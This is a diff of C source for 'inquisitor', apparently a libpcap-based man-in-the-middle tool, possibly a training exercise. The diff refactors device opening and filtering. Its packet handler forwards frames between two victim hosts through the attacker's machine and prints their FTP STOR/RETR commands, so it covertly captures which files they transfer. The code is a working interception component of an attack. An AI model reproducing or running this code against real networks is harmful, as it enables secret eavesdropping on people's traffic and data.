@@ -2,7 +2,6 @@
 #include <stdio.h>
 #include <arpa/inet.h>
 #include <net/ethernet.h>
-#include <pcap/pcap.h>
 #include <netinet/ip.h>
 #include <netinet/tcp.h>
 #include <string.h>
@@ -10,25 +9,9 @@
 #include <sys/ioctl.h>
 #include <net/if.h>
 #include <sys/socket.h>
-#ifdef __linux__
 #include <netinet/ether.h> // only in linux
-#endif
 
-#define ETHERNET_HEADER 14
-#define MIN_IP_HEADER 20
-#define MIN_TCP_HEADER 20
-
-static pcap_t *g_handle = NULL;
-volatile sig_atomic_t	g_signal = 0;
-
-typedef struct fwd_ctx{
-    pcap_t *handle;
-    u_char inq_mac[6];
-    u_char src_mac[6];
-    u_char targ_mac[6];
-    u_char src_ip[4];
-    u_char targ_ip[4];
-} t_fwd_ctx;
+#include "inquisitor.h"
 
 static void put16(u_char *p, uint16_t data){
     // big endian, for 0x0800
@@ -136,8 +119,10 @@ void got_packet(u_char *user, const struct pcap_pkthdr *h, const u_char *bytes){
     if (h->caplen < ETHERNET_HEADER + 20)
         return ;
 
-    /* The ethernet header */
+    /* The Ethernet header */
     const struct ether_header *ethernet = (const struct ether_header *)(bytes);
+
+    // Check if dest is `inquisitor` and source is either of the victims
     u_char new_dst[6];
     if (memcmp(ethernet->ether_dhost, ctx->inq_mac, 6)) // check if dest is inquisitor
         return ;
@@ -147,7 +132,6 @@ void got_packet(u_char *user, const struct pcap_pkthdr *h, const u_char *bytes){
         memcpy(new_dst, ctx->src_mac, 6);
     else
         return;
-    
     // forward packet to the correct dest
     u_char fwd[h->caplen];
     memcpy(fwd, bytes, h->caplen); // copy all bytes
@@ -156,20 +140,26 @@ void got_packet(u_char *user, const struct pcap_pkthdr *h, const u_char *bytes){
     if (pcap_sendpacket(ctx->handle, fwd, h->caplen))  // returns 0 on success
         fprintf(stderr, "Couldn't forward packet: %s\n", pcap_geterr(ctx->handle));
 
+    // Check iternet type
+    // NOTE: not required now that filter already filters only ip packets
     uint16_t ether_type = ntohs(ethernet->ether_type);
     if (ether_type != ETHERTYPE_IP){
         printf("   * Invalid Ethernet type: %hu\n", ether_type);
         return ;
     }
-     /* The IP header */
+    /* The IP header */
     const struct ip *ip = (const struct ip *)(bytes + ETHERNET_HEADER);
     size_t ip_hlen = (size_t)ip->ip_hl * 4;
     if (ip_hlen < MIN_IP_HEADER || h->caplen < ETHERNET_HEADER + ip_hlen) {
         printf("   * Invalid IP header length: %zu bytes\n", ip_hlen);
         return;
     }
-    if (ip->ip_p != IPPROTO_TCP || h->caplen < ETHERNET_HEADER + ip_hlen + MIN_TCP_HEADER) {
+    if (ip->ip_p != IPPROTO_TCP) {
         printf("   * Invalid IP protocol: %i\n", ip->ip_p);
+        return;
+    }
+    if (h->caplen < ETHERNET_HEADER + ip_hlen + MIN_TCP_HEADER) {
+        printf("   * Truncated TCP header\n");
         return;
     }
     /* The TCP header */
@@ -183,69 +173,44 @@ void got_packet(u_char *user, const struct pcap_pkthdr *h, const u_char *bytes){
     /* Packet payload */
     const char *payload = (const char *)(bytes + payload_off);
     size_t payload_len = h->caplen - payload_off;
-    if (payload_len){
-        printf("Jacked a packet with length of [%zu]\n", payload_len);
-        fwrite(payload, 1, payload_len, stdout);
-        printf("\n");
-    }
+    if (payload_len > 4 && (memcmp(payload, "STOR", 4) == 0 || memcmp(payload, "RETR", 4) == 0))
+        fwrite(payload, 1, payload_len, stdout); // print files transmitted
 }
 
-pcap_if_t *get_dev_eth0(pcap_if_t *device) {
-    while (device){
-        if (!strcmp("eth0", device->name)){ // eth0 for linux, en0 for mac
-            printf("%s:\n", device->name);
-            for (pcap_addr_t *a = device->addresses; a; a = a->next) {
-                if (a->addr && a->addr->sa_family == AF_INET){
-                    struct sockaddr_in *sin = (struct sockaddr_in *)a->addr;
-                    char ip[INET_ADDRSTRLEN]; 
-                    inet_ntop(AF_INET, &sin->sin_addr, ip, sizeof(ip));
-                    printf("  ip: %s\n", ip);
-                }
-            }
-            break ;
-        }
-        device = device->next;
-    }
-    return device;
-}
-
-pcap_t *get_devices(pcap_if_t **alldevsp){
+/*
+    NOTE: use `pcap_findalldevs()` and loop through them to find a particular device.
+    Here `eth0` is hardcoded as device name as `eth0` is the primary linux interface name.
+    Use en0 for macOs primary interface name
+*/
+pcap_t *open_session(){
     char errbuf[PCAP_ERRBUF_SIZE] = {0};
 
-    // find all devices
-    if (pcap_findalldevs(alldevsp, errbuf) != 0 || !*alldevsp){
-        printf("Error: pcap error in finding devices\n");
-        return NULL;
-    }
-    pcap_if_t *device = get_dev_eth0(*alldevsp);
-    if (device == NULL) {
-		fprintf(stderr, "Couldn't find default device: %s\n", errbuf);
-		return NULL;
-	}
     // Open the session
     pcap_t *handle; // Session handle
-    handle = pcap_open_live(device->name, BUFSIZ, 1, 1000, errbuf);
-    if (handle == NULL)
-        fprintf(stderr, "Couldn't open device %s: %s\n", device->name, errbuf);
-    return handle;
-}
-
-// Compile and apply the filter
-int filter_devices(){
-    struct bpf_program fp = {0}; // compiled filter expression
-    char filter_exp[] = "ip"; // and (tcp port 21 or tcp port 20 or tcp portrange 30000-30009)"; // filter expression
-
-    if (pcap_compile(g_handle, &fp, filter_exp, 0, PCAP_NETMASK_UNKNOWN) == -1) {
-        fprintf(stderr, "Couldn't parse filter %s: %s\n", filter_exp, pcap_geterr(g_handle));
-        return -1;
+    handle = pcap_open_live(LINUX_INTERFACE_NAME, BUFSIZ, 1, 1000, errbuf);
+    if (handle == NULL){
+        fprintf(stderr, "Couldn't open device %s: %s\n", LINUX_INTERFACE_NAME, errbuf);
+        return NULL;
     }
-    if (pcap_setfilter(g_handle, &fp) == -1){
+
+    // Compile
+    struct bpf_program fp = {0}; // compiled filter expression
+    char filter_exp[] = "ip"; // filter expression
+    if (pcap_compile(handle, &fp, filter_exp, 0, PCAP_NETMASK_UNKNOWN) == -1) {
+        fprintf(stderr, "Couldn't parse filter %s: %s\n", filter_exp, pcap_geterr(handle));
+        pcap_close(handle);
+        return NULL;
+    }
+
+    // Apply the filter
+    if (pcap_setfilter(handle, &fp) == -1){
+        fprintf(stderr, "Couldn't install filter %s: %s\n", filter_exp, pcap_geterr(handle));
+        pcap_close(handle);
         pcap_freecode(&fp);
-        fprintf(stderr, "Couldn't install filter %s: %s\n", filter_exp, pcap_geterr(g_handle));
-        return -1;
+        return NULL;
     }
     pcap_freecode(&fp);
-    return 0;
+    return handle;
 }
 
 /*
@@ -263,7 +228,7 @@ int get_mac_address(u_char mac[6]){
         return -1;
     }
     memset(&ifr, 0, sizeof(ifr));
-    strcpy(ifr.ifr_name, "eth0");
+    strcpy(ifr.ifr_name, LINUX_INTERFACE_NAME);
     if (ioctl(sock, SIOCGIFFLAGS, &ifr) == -1) {
         close(sock);
         return -1;
@@ -311,25 +276,17 @@ int main(int ac, char **av){
         || inet_pton(AF_INET, av[3], &ip_targ) != 1){
             printf("Error: invalid IP address\n");
             return 1;
-        }
-    pcap_if_t *alldevsp = NULL;
-    g_handle = get_devices(&alldevsp);
-    pcap_freealldevs(alldevsp);
-    if (!g_handle)
-        return 1;
+    }
     const u_char *src_ip = (const u_char *)&ip_src.s_addr;
     const u_char *targ_ip = (const u_char *)&ip_targ.s_addr;
     const u_char *src_mac = mac_src.ether_addr_octet;
     const u_char *targ_mac = mac_targ.ether_addr_octet;
     u_char inq_mac[6];
-    if (get_mac_address(inq_mac) == -1){
-        pcap_close(g_handle);
+    if (get_mac_address(inq_mac) == -1)
         return 1;
-    }
-    if (filter_devices()){
-        pcap_close(g_handle);
+    g_handle = open_session();
+    if (!g_handle)
         return 1;
-    }
     if (set_signal_handler() == -1){
         perror("Error setting up signal");
         pcap_close(g_handle);
